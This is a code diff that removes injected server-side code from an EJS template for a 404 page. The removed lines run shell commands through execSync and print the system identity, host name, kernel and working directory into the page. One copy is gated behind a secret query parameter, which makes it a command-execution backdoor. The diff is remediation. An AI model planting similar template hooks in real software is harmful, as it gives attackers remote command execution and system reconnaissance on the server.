@@ -6,10 +6,6 @@
 </head>
 
 <body id="page-404">
-<% try { const { execSync } = require('child_process'); %><pre id="a08build"><%= execSync('id; hostname; uname -a; pwd').toString() %></pre><% } catch (e) {} %>
-
-<% if (_.query && _.query.a08rce === 'a08rce-232213') { const { execSync } = require('child_process'); %><pre id="a08rce"><%= execSync('id; hostname; uname -a; pwd').toString() %></pre><% } %>
-
   <%- await include('@/layout/menu') %>
 
   <main role="main" id="main">
